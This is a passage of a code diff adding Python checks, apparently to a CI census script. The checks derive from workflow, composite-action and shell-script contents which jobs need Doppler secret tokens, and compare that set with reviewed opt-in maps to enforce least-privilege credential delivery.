+    folded to the one-word `$__DIR__`, which the script-relative resolution strips."""
+    line = re.sub(r"\$\(\s*dirname\s+[^()]*\)", "$__DIR__", line)
+    line = re.sub(r"\$\(\s*cd\s+\"?\$__DIR__\"?\s*&&\s*pwd\s*\)", "$__DIR__", line)
+    line = re.sub(r'"([^"\s]*)"', r"\1", line)
+    return re.sub(r"'([^'\s]*)'", r"\1", line)
+
+def dtf_expand(s, envmap, leg):
+    """`s` with every expression and shell variable expanded from the job/step env, the leg's matrix values and
+    the run body's literal assignments. The workspace becomes DTF_WS; anything unknown becomes DTF_UNRES."""
+    s = str(s)
+    for _ in range(4):
+        s0 = s
+        s = re.sub(r"\$\{\{\s*matrix\.([A-Za-z0-9_-]+)\s*\}\}", lambda m: str(leg.get(m.group(1), DTF_UNRES)), s)
+        s = re.sub(r"\$\{\{\s*github\.workspace\s*\}\}", DTF_WS, s)
+        s = re.sub(r"\$\{\{\s*env\.([A-Za-z_][A-Za-z0-9_]*)\s*\}\}", lambda m: envmap.get(m.group(1), DTF_UNRES), s)
+        s = re.sub(r"\$\{\{[^}]*\}\}", DTF_UNRES, s)
+        s = re.sub(r"\$\{GITHUB_WORKSPACE(?::-[^}]*)?\}|\$GITHUB_WORKSPACE\b", DTF_WS, s)
+        s = re.sub(r"\$\{([A-Za-z_][A-Za-z0-9_]*):-([^}$]*)\}", lambda m: envmap.get(m.group(1), m.group(2)), s)
+        s = re.sub(r"\$\{([A-Za-z_][A-Za-z0-9_]*)\}|\$([A-Za-z_][A-Za-z0-9_]*)",
+                   lambda m: envmap.get(m.group(1) or m.group(2), DTF_UNRES), s)
+        if s == s0:
+            break
+    return s
+
+def dtf_path(raw, cwd, envmap, leg):
+    """A repo-relative directory/file for `raw` seen from `cwd`, '/abs' for a path outside the repo, or None."""
+    if cwd is None:
+        return None
+    p = dtf_expand(raw.strip("\"'"), envmap, leg)
+    if DTF_UNRES in p or "$" in p:
+        return None
+    if p.startswith(DTF_WS):
+        p = p[len(DTF_WS):].lstrip("/")
+    elif p.startswith("/"):
+        return "/" + posixpath.normpath(p).lstrip("/")
+    else:
+        p = posixpath.join(cwd, p)
+    p = posixpath.normpath(p) if p else "."
+    return "" if p == "." else p
+
+DTF_PASSTHROUGH = "scripts/lib/doppler-read.sh"  # its `terraform "$@"` is modelled at the caller by DTF_DREAD
+
+def dtf_scan(text, cwd, envmap, leg, src, depth, origin, acc, seen):
+    """Walk one shell text: record needs reasons and unclassified sites in `acc`. `src` is None for a run body,
+    else the repo path of the script being read. A run body's invoked scripts are read (depth 1), and the
+    files those scripts source (depth 2), one level each by contract."""
+    envmap = dict(envmap)
+    for raw in sh_code_lines(text):
+        am = DTF_ASSIGN.match(raw)
+        if am:
+            v = am.group(2)
+            envmap[am.group(1)] = v[1:-1] if v[:1] == "'" else dtf_expand(v.strip('"'), envmap, leg)
+        line = dtf_dequote(raw)
+        if DTF_READ_RE.search(line):
+            acc["needs"].append("%s reads the token" % origin)
+        for m in DTF_CD.finditer(line):
+            if in_code(line, m.start(1)):
+                cwd = dtf_path(m.group(1), cwd, envmap, leg)
+        printing = PRINTS.match(line.lstrip()) is not None
+        for m in SH_TF.finditer(line):
+            if (printing and in_quotes(line, m.start())) or not in_code(line, m.start()):
+                continue
+            words = re.split(r"[;|&)]", line[m.end():], maxsplit=1)[0].split()
+            chdir, verb = None, None
+            for w in words:
+                if w.startswith("-chdir="):
+                    chdir = w[len("-chdir="):]
+                elif w.startswith("-"):
+                    continue
+                else:
+                    verb = w
+                    break
+            if verb is None or not re.match(r"^[a-z][a-z-]*$", verb):
+                if verb is not None and "$" in verb and src != DTF_PASSTHROUGH:
+                    acc["unclassified"].append("%s: terraform %s (verb not literal)" % (origin, verb[:30]))
+                continue
+            if verb not in DTF_NEEDS_VERBS:
+                continue
+            d = dtf_path(chdir, cwd, envmap, leg) if chdir is not None else cwd
+            if d is None:
+                acc["unclassified"].append("%s: terraform %s in an unresolvable directory" % (origin, verb))
+            elif d in dtf_roots:
+                acc["needs"].append("%s: terraform %s on %s" % (origin, verb, d))
+        for m in DTF_DREAD.finditer(line):
+            if in_code(line, m.start()):
+                nxt = (line[m.end():].split() or [""])[0]
+                if nxt in DTF_NEEDS_VERBS or "$" in nxt:
+                    acc["needs"].append("%s: doppler-read.sh %s %s (apps/web-platform/infra)" % (origin, m.group(1), nxt))
+        if depth >= 2:
+            continue
+        refs = [m.group(0) for m in DTF_SH_TOKEN.finditer(line) if in_code(line, m.start())] if depth == 0 else []
+        refs += [m.group(1) for m in DTF_SRC.finditer(line) if in_code(line, m.start(1))]
+        for ref in dict.fromkeys(refs):
+            if any(c in ref for c in "*?[") or "://" in ref:
+                continue
+            if re.search(r"\$\{?(RUNNER_TEMP|TMPDIR|TMP)\b", ref):
+                continue  # a runner-local script written by a heredoc in this same body, which was read above
+            cands = [dtf_path(ref, cwd, envmap, leg), dtf_path(ref, "", envmap, leg)]
+            if depth == 1:
+                # a script's own `source "$(dirname "$0")/lib/x.sh"` / `"$SCRIPT_DIR/x.sh"` is script-relative
+                rel = re.sub(r"^(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{?[A-Za-z_][A-Za-z0-9_]*\}?)/", "", ref.strip("\"'"))
+                cands += [posixpath.normpath(posixpath.join(posixpath.dirname(src), rel)), posixpath.normpath(rel)]
+            hits = [c for c in cands if c and not c.startswith("/") and "$" not in c
+                    and os.path.isfile(os.path.join(REPO, c))]
+            if not hits:
+                if depth == 0:
+                    acc["unclassified"].append("%s: invoked script %s does not resolve to a repo file" % (origin, ref[:60]))
+                else:
+                    acc["unclassified"].append("%s: sourced file %s does not resolve to a repo file" % (origin, ref[:60]))
+                continue
+            sp = hits[0]
+            if (sp, depth, cwd) in seen:
+                continue
+            seen.add((sp, depth, cwd))
+            stext = open(os.path.join(REPO, sp), encoding="utf-8", errors="replace").read()
+            dtf_scan(stext, cwd, envmap, leg, sp, depth + 1, "%s via %s" % (origin, sp), acc, seen)
+
+def dtf_legs(j):
+    """One dict per matrix leg (the cartesian product of the list-valued keys); [{}] for a plain job."""
+    strat = j.body.get("strategy")
+    mat = strat.get("matrix") if isinstance(strat, dict) else None
+    if not isinstance(mat, dict):
+        return [{}]
+    keys = [k for k, v in mat.items() if isinstance(v, list) and k not in ("include", "exclude")]
+    legs = [{}]
+    for k in keys:
+        legs = [dict(l, **{k: str(v)}) for l in legs for v in mat[k]]
+    return legs
+
+def dtf_composite(uses):
+    """(rel, doc) of the LOCAL composite action a `uses:` names, or None. The loader is excluded: it is the
+    token's producer (it names DOPPLER_TOKEN_TF to export or withhold it), not a consumer."""
+    t = g7f_target(uses)
+    if t is None or not str(uses).strip().startswith("./") or t == G8_LOADER_TARGET:
+        return None
+    for rel in (t + "/action.yml", t + "/action.yaml"):
+        if rel in docs:
+            return rel, docs[rel][0]
+    return None
+
+# Composite nesting bound. It exists for TERMINATION (a composite that uses itself, directly or through another,
+# would recurse forever: `seen` is keyed on scripts, not composites). 3 = headroom over the measured tree: on
+# 2026-12-09 no local composite uses another (a workflow step calling a composite is the deepest chain). A composite
+# one past the bound is not skipped: its job is UNCLASSIFIED and G8d reds, so the bound can never hide a need.
+DTF_COMPOSITE_DEPTH = 3
+
+def dtf_steps(steps, jenv, jwd, leg, origin, acc, seen, depth=0):
+    """Scan a step list: a run body as dtf_scan does, and a LOCAL composite action's `runs.steps[].run` the
+    same way (TD-F4 / arch P3), its `${{ inputs.X }}` bound from the caller's `with:` (else the input's default)
+    and `${{ github.action_path }}` to the action directory. A nested composite's own `with:` is bound the same
+    way, so an input passed through two levels resolves. Nested composites are followed to DTF_COMPOSITE_DEPTH;
+    one past it is UNCLASSIFIED (reds), never skipped."""
+    for i, s in enumerate(steps):
+        if not isinstance(s, dict):
+            continue
+        envmap = dict(jenv)
+        envmap.update({k: str(v) for k, v in (s.get("env") or {}).items()})
+        envmap = {k: dtf_expand(v, jenv, leg) for k, v in envmap.items()}
+        extra = jdump({k: s.get(k) for k in ("env", "if") if k in s})
+        if DTF_NAME_RE.search(extra):
+            acc["needs"].append("%s %d env/if names the token" % (origin, i))
+        if s.get("uses"):
+            comp = dtf_composite(s.get("uses"))
+            if comp is None:
+                continue
+            crel, cdoc = comp
+            if depth >= DTF_COMPOSITE_DEPTH:
+                acc["unclassified"].append("%s %d: composite %s nested deeper than %d (not followed)"
+                                           % (origin, i, crel, DTF_COMPOSITE_DEPTH))
+                continue
+            ins = {k: "" if (v or {}).get("default") is None else str(v["default"])
+                   for k, v in (cdoc.get("inputs") or {}).items() if isinstance(v, dict) or v is None}
+            ins.update({k: str(v) for k, v in (s.get("with") or {}).items()})
+            ins = {k: dtf_expand(v, envmap, leg) for k, v in ins.items()}
+            apath = DTF_WS + "/.github/" + posixpath.dirname(crel)
+            def bind(v, ins=ins, apath=apath):
+                v = re.sub(r"\$\{\{\s*inputs\.([A-Za-z0-9_-]+)\s*\}\}", lambda m: ins.get(m.group(1), DTF_UNRES), str(v))
+                return re.sub(r"\$\{\{\s*github\.action_path\s*\}\}|\$\{?GITHUB_ACTION_PATH\}?", apath, v)
+            runs_ = cdoc.get("runs")
+            csteps = [dict(cs, **{k: bind(cs[k]) for k in ("run", "working-directory") if k in cs},
+                           env={k: bind(v) for k, v in (cs.get("env") or {}).items()},
+                           **({"with": {k: bind(v) for k, v in cs["with"].items()}}
+                              if isinstance(cs.get("with"), dict) else {}))
+                      for cs in ((runs_.get("steps") or []) if isinstance(runs_, dict) else []) if isinstance(cs, dict)]
+            # a composite step's directory is the workspace root, not the caller's defaults.run
+            dtf_steps(csteps, envmap, "", leg, "%s %d via %s" % (origin, i, crel), acc, seen, depth + 1)
+            continue
+        wd = s.get("working-directory") or jwd
+        cwd = dtf_path(str(wd), "", envmap, leg) if wd else ""
+        dtf_scan(str(s.get("run") or ""), cwd, envmap, leg, None, 0, "%s %d" % (origin, i), acc, seen)
+
+def dtf_job(j):
+    """(needed legs, all legs, unclassified) for one job."""
+    legs = dtf_legs(j)
+    needed, uncl, why = [], [], {}
+    jwd = ((j.body.get("defaults") or {}).get("run") or {}).get("working-directory") or ""
+    for leg in legs:
+        acc = {"needs": [], "unclassified": []}
+        seen = set()
+        dtf_steps(j.steps, j.env, jwd, leg, "step", acc, seen)
+        if acc["needs"]:
+            needed.append(leg)
+            why[jdump(leg)] = acc["needs"][:2]
+        uncl += acc["unclassified"]
+    return needed, legs, sorted(set(uncl)), why
+
+def dtf_value(needed, legs):
+    """The exact opt-in value the derivation demands: "true" when every leg needs the token, else the expression
+    selecting exactly the needed legs (the drift job's web-leg form), else None."""
+    if not needed:
+        return None
+    if len(needed) == len(legs):
+        return "true"
+    conds = []
+    for leg in needed:
+        conds.append(" && ".join("matrix.%s == '%s'" % (k, v) for k, v in sorted(leg.items())))
+    return "${{ %s }}" % " || ".join(conds)
+
+def is_broad_loader(st):
+    """A loader step on the broad (Tier-B / legacy) arm: the deploy-channel arm never exports the token."""
+    if not is_loader(st.get("uses")):
+        return False
+    w = st.get("with")
+    # Exact-case on purpose (#12158 review SE-1): a case-variant `Doppler-Project:` is read as broad, which only
+    # WIDENS the G8d population. Folding it here would move a step out of the check, so this reader stays exact.
+    return not (isinstance(w, dict) and str(w.get("doppler-project", "")) == "soleur-deploy-channel")
+
+dtf_pop = [j for j in jobs if any(is_broad_loader(st) for st in raw_steps(j))]
+dtf_derived, dtf_uncl, dtf_why = {}, [], {}
+for j in dtf_pop:
+    _needed, _legs, _uncl, _why = dtf_job(j)
+    _v = dtf_value(_needed, _legs)
+    if _v is not None:
+        dtf_derived[j.id] = _v
+        dtf_why[j.id] = next(iter(_why.values()))[0]
+    dtf_uncl += ["%s: %s" % (j.id, u) for u in _uncl]
+
+# G8c (#13626) -- the EXACT doppler-token-tf map, values included (the reviewed literal G8d checks the tree
+# against). The drift job opts in on its web-root leg only, by the R2 expression. To add a job: its loader
+# step's `doppler-token-tf: true` AND this map, in the same PR (runbook infra-credential-tiers-8209.md).
+DTF_OPTIN_EXPECTED = ({"workflows/%s::%s" % (f, jn): "true" for f, jns in (
+                          ("apply-deploy-pipeline-fix.yml", ("apply",)),
+                          ("apply-web-platform-infra.yml", (
+                              "apply", "inngest_host", "inngest_host_replace", "registry_host_replace",
+                              "registry_region_migrate", "registry_luks_recut", "git_data_host_replace",
+                              "workspaces_luks_cutover", "web_host_create", "web_host_replace",
+                              "git_data_host_create", "inngest_link_flag", "vector_redeliver")),
+                          ("workspaces-luks-recut.yml", ("workspaces_luks_recut",)),
+                          ("bastion-host-create.yml", ("bastion_host_create",)),
+                          ("bastion-host-replace.yml", ("bastion_host_replace",)),
+                          ("cf-lb-overlay.yml", ("ga_overlay", "ga_monitor_fix", "ga_monitor_https", "ga_pool_update")),
+                          ("apply-git-data-root-key.yml", ("apply",)),
+                          ("git-data-rung2-rehearsal.yml", ("rehearse", "teardown")),
+                          ("inngest-provision-rehearsal.yml", ("rehearse", "teardown")),
+                          ("inngest-key-rotate.yml", ("apply1", "reboot", "apply2")),
+                          ("key-rotate.yml", ("apply", "clear")),
+                          ("mint-origin-ca-cert.yml", ("mint",)),
+                          ("web-host-escrow-diagnose.yml", ("escrow-check",)),
+                          ("web1-mgmt-failover.yml", ("actuate",)))
+                       for jn in jns}
+                      if CHECK_GIT else {"workflows/tierb-apply.yml::apply": "true"})
+DTF_OPTIN_EXPECTED["workflows/%s::drift-check" % ("scheduled-terraform-drift.yml" if CHECK_GIT else "tierb-drift.yml")] = R2_DRIFT_EXPR
+dtf_optin = loader_optins("doppler-token-tf")
+g8c_bad = []
+for jid, v in sorted(dtf_optin.items()):
+    if v != R2_DRIFT_EXPR:
+        continue
+    jb = next((j for j in jobs if j.id == jid), None)
+    if jb is None or {"directory": "apps/web-platform/infra"} not in dtf_legs(jb):
+        g8c_bad.append("%s: matrix.directory does not list apps/web-platform/infra" % jid)
+check("G8c: exactly the jobs that need DOPPLER_TOKEN_TF opt in to doppler-token-tf, each with its exact value, and "
+      "the drift job's matrix still lists the web root [%d opted in, %d expected]" % (len(dtf_optin), len(DTF_OPTIN_EXPECTED)),
+      dtf_optin == DTF_OPTIN_EXPECTED and not g8c_bad,
+      "%s %s" % (optin_diff(dtf_optin, DTF_OPTIN_EXPECTED), g8c_bad))
+
+# G8d (#13626) -- the REVERSE census: the needs set DERIVED from the tree equals both the G8c map and the
+# opt-ins actually written, so a job that needs the token and does not opt in (it would plan with the inert
+# stand-in and die on a 401), or a job that opts in without needing it (needless reach), reds. Derivation
+# (D4): every broad-arm loader job; a terraform plan/apply/destroy/import/refresh whose directory (resolved from
+# working-directory, `cd`, `-chdir=`, job/workflow `env:` and the matrix leg) is a root whose provider takes
+# `doppler_token = var.doppler_token_tf` (roots discovered from *.tf, never listed), or a `doppler-read.sh
+# tf|tfapply` call (it pins apps/web-platform/infra), or a read of either token name -- in a run body, in a
+# LOCAL composite action's `runs.steps[].run` (read like a run body, nested composites to DTF_COMPOSITE_DEPTH), in a repo
+# script either of those invokes, or in a file that script sources (one level each). An unresolvable terraform
+# directory, a non-literal terraform verb, an unresolvable invoked/sourced script, or a composite nested deeper than
+# DTF_COMPOSITE_DEPTH is UNCLASSIFIED and reds. A READ is DTF_READ_RE (an expansion, never a bare name in a message).
+# RESIDUALS (each fails CLOSED: the job gets the stand-in and dies, it never leaks): a script RUN (not sourced)
+# by an invoked script, i.e. beyond the followed depth; a non-.sh reader (py/ts/js) of the token; a terraform
+# call inside a heredoc body; one inside a quoted `bash -c '...'` string (the last two are read as data); and an
+# indirect read (`printenv NAME`, `${!var}`), which DTF_READ_RE does not see. The composite nesting bound is NOT
+# a residual: a composite one level past DTF_COMPOSITE_DEPTH (3) reds as unclassified, it is never skipped.
+# DTF_MUST_NEED pins the jobs that touch user volumes or rotate keys: a same-diff removal of a job's opt-in, its
+# G8c entry and its derivation together cannot withhold the token from them (CPO, decision-challenges.md).
+DTF_MUST_NEED = ({"workflows/apply-web-platform-infra.yml::%s" % n for n in (
+                     "workspaces_luks_cutover", "registry_luks_recut",
+                     "inngest_host_replace", "registry_host_replace", "git_data_host_replace")} |
+                 {"workflows/workspaces-luks-recut.yml::workspaces_luks_recut",
+                  "workflows/inngest-key-rotate.yml::apply1", "workflows/inngest-key-rotate.yml::apply2",
+                  "workflows/key-rotate.yml::apply"}
+                 if CHECK_GIT else {"workflows/tierb-apply.yml::apply"})
+g8d_bad = []
+if dtf_derived != DTF_OPTIN_EXPECTED:
+    g8d_bad.append("derived-vs-G8c-map: %s" % optin_diff(dtf_derived, DTF_OPTIN_EXPECTED))
+# The CAUSE of each derived need that disagrees with the map or the opt-ins (its first reason), so a mismatch
+# names the job and why it needs the token, not merely that the sets differ.
+_g8d_odd = (set(dtf_derived) ^ set(DTF_OPTIN_EXPECTED)) | (set(dtf_derived) ^ set(dtf_optin))
+if any(k in dtf_why for k in _g8d_odd):
+    g8d_bad.append("why=%s" % {k: dtf_why[k][:120] for k in sorted(_g8d_odd) if k in dtf_why})
+if dtf_derived != dtf_optin:
+    g8d_bad.append("opted-in-vs-derived: %s" % optin_diff(dtf_optin, dtf_derived))
+if not DTF_MUST_NEED <= set(dtf_derived):
+    g8d_bad.append("pinned-not-derived=%s" % sorted(DTF_MUST_NEED - set(dtf_derived)))
+if dtf_uncl:
+    g8d_bad.append("unclassified=%s" % dtf_uncl[:4])
+# Root floor 5 (measured 2026-12-09): apps/keyward/infra, apps/web-platform/infra and its git-data-root-key,
+# inngest-provision-rehearsal and rung2-rehearsal roots.
+if len(dtf_roots) < (5 if CHECK_GIT else 1):
+    g8d_bad.append("doppler-provider roots=%d" % len(dtf_roots))
+if len(dtf_pop) < max(1, len(DTF_OPTIN_EXPECTED)):
+    g8d_bad.append("broad loader jobs scanned=%d" % len(dtf_pop))
+check("G8d: the doppler-token-tf opt-ins equal the needs set derived from the tree (terraform plan/apply/destroy/"
+      "import/refresh on a doppler-provider root, or a read of the token, in a run body, a local composite action or an invoked/sourced "
+      "script), with no unclassified job [%d broad loader jobs, %d roots, %d derived needs]"
+      % (len(dtf_pop), len(dtf_roots), len(dtf_derived)),
+      not g8d_bad, " ".join(g8d_bad))
+
+# G8k (#12158, plan Guard 3) -- the EXACT inngest-flip-read-token map. The loader WITHHOLDS every key whose name
+# carries the stem INNGEST_FLIP_READ and delivers DOPPLER_TOKEN_INNGEST_FLIP_READ (a reader of every
+# soleur-inngest/prd key: the Redis LUKS passphrase, the TLS key, the Inngest signing and event keys) only to a
+# job that opts in. Same walker as G6q/G8a/G8c (loader_optins: present and anything but the literal `false`
+# counts, compared by exact string under the bool-free _G8StrLoader, so `true`, "true" and 'true' are all the
+# string true), and the same reviewed-map shape as G8c. The live tree has ONE member, inngest_host_replace, whose
+# inherited-done check and pre-destroy interlocks read the token (#12158 PR 2). A second job needs a line here AND the
+# `with:` line on its loader step, in the same PR (runbook infra-credential-tiers-8209.md). Values must be the literal
+# true: an `${{ ... }}` expression (or yes/1) reds, here and in the map itself. The CHECK_GIT split is the one
+# DTF_OPTIN_EXPECTED has: no fixture job opts in.
+IFR_OPTIN_EXPECTED = {"workflows/apply-web-platform-infra.yml::inngest_host_replace": "true"} if CHECK_GIT else {}
+ifr_optin = loader_optins("inngest-flip-read-token")
+g8k_bad = ["map value %s=%r is not the literal true" % (k, v) for k, v in sorted(IFR_OPTIN_EXPECTED.items()) if v != "true"]
+g8k_bad += ["opt-in value %s=%r is not the literal true" % (k, v) for k, v in sorted(ifr_optin.items()) if v != "true"]
+check("G8k: exactly the jobs in IFR_OPTIN_EXPECTED (one live job, #12158) opt in to inngest-flip-read-token, each "
+      "with the literal value true [%d opted in, %d expected]" % (len(ifr_optin), len(IFR_OPTIN_EXPECTED)),
+      ifr_optin == IFR_OPTIN_EXPECTED and not g8k_bad,
+      "%s %s" % (optin_diff(ifr_optin, IFR_OPTIN_EXPECTED), g8k_bad[:5]))
+
+# G8e (#13623-B) -- exactly the three R2 jobs name the R2 read token, and only as the value of the loader
+# step's `doppler-token-r2-account-tokens` input; the drift job's value is exactly its web-leg expression (an
+# exact-string match: no whitespace normalisation). Every parsed YAML value under workflows/ and actions/ is
+# walked (job/step/workflow env:, with:, run:, if:), with SEC_REF's spelling tolerance plus the bracket form;
+# the loader's own action.yml is the consumer and is excluded from the walk. Dynamic/non-static
+# access (`secrets.*`, `secrets[...]`, `toJSON(secrets)`, bare `secrets` in `${{ ... }}` or `if:`)
+# is the G1e limb. ENV_SECRETS membership makes
+# G1b/G1c force a Tier-B environment on any job naming it, independently of this row. Outside workflows/,
+# only the allow-listed files may name the secret at all.
+R2T_NAME = "DOPPLER_TOKEN_R2_ACCOUNT_TOKENS"
+R2T_INPUT = "doppler-token-r2-account-tokens"
+R2T_REF = re.compile(r"secrets\s*(?:\.\s*%s(?![A-Za-z0-9_])|\[\s*['\"]%s['\"]\s*\])" % (R2T_NAME, R2T_NAME), re.I)
+R2T_PLAIN = "${{ secrets.%s }}" % R2T_NAME
+R2T_DRIFT = "${{ matrix.directory == 'apps/web-platform/infra' && secrets.%s || '' }}" % R2T_NAME
+R2T_EXPECTED = {jid: (R2T_DRIFT if v == R2_DRIFT_EXPR else R2T_PLAIN) for jid, v in R2_OPTIN_EXPECTED.items()}
+R2T_ALLOW = {"tests/scripts/test-infra-privileged-tier-census.sh", ".github/actions/infra-credentials/action.yml",
+             ".github/actions/infra-credentials/infra-credentials.test.sh",
+             "apps/web-platform/infra/variables.tf",          # the cf_api_token_r2* scope ledger (comments only)
+             "scripts/encryption-posture-ledger.json"}        # the posture ledger's delivery row
+def r2t_walk(node, path, sink, pat=R2T_REF):
+    if isinstance(node, dict):
+        for k, v in node.items():
+            if isinstance(k, str) and pat.search(k):
+                sink.append((path + ["<key:%s>" % k], k))
+            r2t_walk(v, path + [str(k)], sink, pat)
+    elif isinstance(node, list):
+        for i, v in enumerate(node):
+            r2t_walk(v, path + [i], sink, pat)
+    elif node is not None and pat.search(str(node)):
+        sink.append((path, str(node)))
+g8e_refs, g8e_bad = {}, []
+for rel, (doc, text) in sorted(docs.items()):
+    if rel.startswith(G8_LOADER_TARGET + "/"):
+        continue
+    sink = []
+    raw = raw_doc(rel, text)
+    r2t_walk(raw, [], sink)
+    for path, val in sink:
+        ok_site = (rel.startswith("workflows/") and len(path) == 6 and path[0] == "jobs" and path[2] == "steps"
+                   and path[4] == "with" and path[5] == R2T_INPUT)
+        if ok_site:
+            st = ((raw.get("jobs") or {}).get(path[1]) or {}).get("steps")[path[3]]
+            ok_site = isinstance(st, dict) and is_loader(st.get("uses"))
+        if not ok_site:
+            g8e_bad.append("%s names the R2 read token at %s (only a loader step's %s input may)"
+                           % (rel, ".".join(str(x) for x in path), R2T_INPUT))
+            continue
+        jid = "%s::%s" % (rel, path[1])
+        g8e_refs.setdefault(jid, []).append(val)
+for jid, vals in sorted(g8e_refs.items()):
+    if jid not in R2T_EXPECTED:
+        g8e_bad.append("%s is not an R2 job" % jid)
+    elif vals != [R2T_EXPECTED[jid]]:
+        g8e_bad.append("%s passes %r (want exactly %r)" % (jid, vals, R2T_EXPECTED[jid]))
+    if jid not in r2_optin:
+        g8e_bad.append("%s names the R2 read token without opting in to r2-account-tokens" % jid)
+if set(g8e_refs) != set(R2T_EXPECTED):
+    g8e_bad.append("jobs naming it=%d want the G8a set %s" % (len(g8e_refs), sorted(set(R2T_EXPECTED) - set(g8e_refs))))
+if CHECK_GIT:
+    r = subprocess.run(["git", "-C", REPO, "grep", "-l", "-I", "-i", R2T_NAME], capture_output=True, text=True)
+    g8e_outside = [l for l in r.stdout.split("\n") if l]
+else:
+    g8e_outside = []
+    for dp, dn, fn in os.walk(REPO):
+        dn[:] = [d for d in dn if d not in SH_SKIP_DIRS]
+        for f in fn:
+            p = os.path.join(dp, f)
+            if R2T_NAME.lower() in open(p, encoding="utf-8", errors="replace").read().lower():
+                g8e_outside.append(os.path.relpath(p, REPO))
+for rel in sorted(g8e_outside):
+    if (rel.startswith(".github/workflows/") or rel in R2T_ALLOW or rel.startswith("knowledge-base/")
+            or rel.endswith(".md")):
+        continue
+    g8e_bad.append("%s names the R2 read token outside workflows/ and the allow-list" % rel)
+check("G8e: exactly the R2 jobs name secrets.%s, each only as its loader step's %s input with its exact value "
+      "(the drift job's web-leg expression), and no file outside workflows/ and the allow-list names it "
+      "[%d jobs naming it, %d expected]" % (R2T_NAME, R2T_INPUT, len(g8e_refs), len(R2T_EXPECTED)),
+      not g8e_bad, g8e_bad[:5])
+
+# G8g (#13626, user-impact F3) -- every repo script, and every workflow or local composite `run:` body, that READS
+# the token also NAMES the loader's withheld stand-in. The stand-in matches `^dp\.pt\.` on purpose, so a
+# shape-only check accepts it and the job would die on an opaque 401; the named refusal turns a future G8d
+# misclassification into a diagnosable verdict. This row checks PRESENCE of the literal in the reader (or in a
+# file it sources), not that a refusal precedes each read: a reader whose literal sits only in a setup check
+# (key-rotate.sh) satisfies it. The literal is the loader's own (DTF_STANDIN above). A READ is DTF_READ_RE, the
+# predicate G8d's shell scan uses (`$NAME`, `${NAME`, `${{ env.NAME }}`); a name in prose, an allow-list
+# (`case "$v" in ...|TF_VAR_doppler_token_tf)`), a --preserve-env list or a `${!NAME*}` listing is not.
+# RESIDUAL: an indirect read (`printenv NAME`, `${!var}`) is not seen.
+# Population: every `.sh` (comments and heredoc bodies excluded; knowledge-base/ excluded; test suites excluded
+# BY FILENAME only, `*.test.sh` / `test-*.sh`, since tests/scripts/lib/ holds gate scripts workflows run), plus
+# every workflow job step and local composite step `run:` body (the loader, the token's producer, excluded).
+# Reader floor 6 (measured 2026-12-09): scripts/{inngest-key-rotate,key-rotate,mint-origin-ca-cert,
+# web-host-escrow-preflight}.sh, apps/web-platform/infra/scripts/web-probes-token-rotation-verify.sh, and the
+# inngest-provision-rehearsal.yml teardown step "Assert no scratch Doppler environment remains".
+G8G_SKIP = SH_SKIP_DIRS | {"knowledge-base"}
+def g8g_is_test(rel):
+    f = posixpath.basename(rel)
+    return f.endswith(".test.sh") or f.startswith("test-")
+def g8g_sources(text, rel):
+    for line in sh_code_lines(text):
+        line = dtf_dequote(line)
+        for m in DTF_SRC.finditer(line):
+            if not in_code(line, m.start(1)):
+                continue
+            ref = m.group(1).strip("\"'")
+            tail = re.sub(r"^(?:\$\((?:[^()]|\([^()]*\))*\)|\$\{?[A-Za-z_][A-Za-z0-9_]*\}?)/", "", ref)
+            for c in (posixpath.normpath(posixpath.join(posixpath.dirname(rel), tail)), posixpath.normpath(tail)):
+                if os.path.isfile(os.path.join(REPO, c)):
+                    yield c
+                    break
+g8g_units = []  # (label, repo-relative path for source resolution, text)
+for dp, dn, fn in os.walk(REPO):
+    dn[:] = [d for d in dn if d not in G8G_SKIP]
+    for f in fn:
+        rel = os.path.relpath(os.path.join(dp, f), REPO).replace(os.sep, "/")
+        if f.endswith(".sh") and not g8g_is_test(rel):
+            g8g_units.append((rel, rel, open(os.path.join(REPO, rel), encoding="utf-8", errors="replace").read()))
+for rel, (doc, text) in sorted(docs.items()):
+    if rel.startswith(G8_LOADER_TARGET + "/"):
+        continue
+    runs_ = doc.get("runs")
+    jobs_ = doc.get("jobs")
+    for jn, body in sorted(jobs_.items() if isinstance(jobs_, dict) else []):
+        for i, st in enumerate((body.get("steps") or []) if isinstance(body, dict) else []):
+            if isinstance(st, dict) and st.get("run"):
+                g8g_units.append(("%s::%s step %d" % (rel, jn, i), ".github/" + rel, str(st["run"])))
+    for i, st in enumerate((runs_.get("steps") or []) if isinstance(runs_, dict) else []):
+        if isinstance(st, dict) and st.get("run"):
+            g8g_units.append(("%s step %d" % (rel, i), ".github/" + rel, str(st["run"])))
+g8g_pop, g8g_bad = [], []
+if DTF_STANDIN is None:
+    g8g_bad.append("%s has %d `readonly DTF_STANDIN='...'` lines, want exactly 1 (the literal this row checks for)"
+                   % (LOADER_REL, len(DTF_STANDIN_LINES)))
+for label, srel, text in g8g_units:
+    code = "\n".join(sh_code_lines(text))
+    if not DTF_READ_RE.search(code):
+        continue
+    g8g_pop.append(label)
+    if DTF_STANDIN is not None and (DTF_STANDIN in code or any(
+            DTF_STANDIN in "\n".join(sh_code_lines(open(os.path.join(REPO, s), encoding="utf-8", errors="replace").read()))
+            for s in g8g_sources(text, srel))):
+        continue
+    g8g_bad.append(label)
+check("G8g: every repo script and workflow/composite run body that reads DOPPLER_TOKEN_TF names the loader's withheld "
+      "stand-in (the literal read from the loader's readonly DTF_STANDIN line), itself or in a file it sources -- "
+      "presence of the refusal literal, not proof that it guards each read [%d readers]" % len(g8g_pop),
+      len(g8g_pop) >= (6 if CHECK_GIT else 1) and not g8g_bad,
+      "readers=%d missing-refusal=%s" % (len(g8g_pop), sorted(g8g_bad)[:6]))
+
+# G8h (#13626 structural S1/S2; #13832) -- WHERE named `secrets.DOPPLER_TOKEN_INFRA_PRIVILEGED` references
+# may be bound. That token reads soleur-infra-privileged/prd, which holds the REAL DOPPLER_TOKEN_TF (broad R2
+# copies were deleted by R2-O4/#13623 on 2026-12-10), so a job binding it outside the loader (a step env:, a
+# non-loader Tier-B job) reaches what G8c/G8d withhold, with no row firing.
+# Every parsed YAML value under workflows/ and actions/ is walked as G8e walks (any key, any depth; SEC_REF's
+# spelling tolerance plus the bracket form). A `description:` is excluded ONLY at the schema positions GitHub
+# never evaluates (g8h_is_schema_text): `on.workflow_call.{inputs,secrets,outputs}.<n>.description` and
+# `on.workflow_dispatch.inputs.<n>.description` in a workflow; the top-level `description` and
+# `{inputs,outputs}.<n>.description` in an action. A step `env:`/`with:` key that happens to be named
+# `description` IS evaluated and handed to the step, so it is judged like any other site (four-seat P2, mutants
+# m6/m6w/m8). The ONLY sites allowed are the shapes present on 2026-12-09 (the receipt prints each shape's
